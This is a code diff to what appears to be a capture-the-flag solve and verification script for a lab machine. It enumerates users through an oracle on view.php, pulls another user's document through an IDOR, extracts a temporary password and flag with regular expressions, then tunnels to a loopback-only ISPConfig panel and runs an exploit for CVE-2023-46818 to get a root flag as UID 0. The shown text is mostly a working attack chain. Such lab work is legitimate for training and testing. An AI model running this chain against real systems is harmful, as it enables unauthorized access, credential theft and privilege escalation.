@@ -102,24 +102,24 @@ def register_and_upload():
     )
     known_empty = requests.get(
         BASE + "/view.php",
-        params={"username": "admin", "file": "missing.pdf"},
+        params={"username": "tobias", "file": "missing.pdf"},
         allow_redirects=False,
         timeout=20,
     )
-    if unknown.status_code != 302 or unknown.headers.get("Location") != "/":
-        raise RuntimeError("unknown-user response did not match the expected redirect")
+    if unknown.status_code != 200 or b"User not found" not in unknown.content:
+        raise RuntimeError("unknown-user response did not match the expected oracle")
     if known_empty.status_code != 200 or b"File does not exist." not in known_empty.content:
         raise RuntimeError("known-user / missing-file response did not match the expected oracle")
 
     leaked = requests.get(
         BASE + "/view.php",
-        params={"username": "amanda", "file": "welcome.odt"},
+        params={"username": "amanda", "file": "privacy.odt"},
         timeout=20,
     )
     if leaked.status_code != 200 or not leaked.content.startswith(b"PK"):
         raise RuntimeError("Amanda's ODT document was not disclosed through the IDOR")
     text = extract_odt_text(leaked.content)
-    password_match = re.search(r"temporary administrator password is:\s*(\S+)", text, re.I)
+    password_match = re.search(r"temporary application password is:\s*(\S+)", text, re.I)
     flag_match = re.search(r"TTP\{[a-z2-7]{16}\}", text)
     if not password_match or not flag_match:
         raise RuntimeError("the leaked ODT did not contain the expected credential and Flag")
@@ -319,7 +319,7 @@ def main():
             stderr=subprocess.DEVNULL,
         )
         wait_tunnel(tunnel, 18080)
-        root_output = exploit_ispconfig("Nocturnal-Admin-2026!")
+        root_output = exploit_ispconfig(tobias_password)
         if not re.search(r"(?m)^0$", root_output) or EXPECTED["root"] not in root_output:
             raise RuntimeError("CVE-2023-46818 did not return the exact Root Flag as UID 0")
         print("PASS: loopback-only ISPConfig through SSH tunnel, real CVE-2023-46818, exact Root Flag as root")
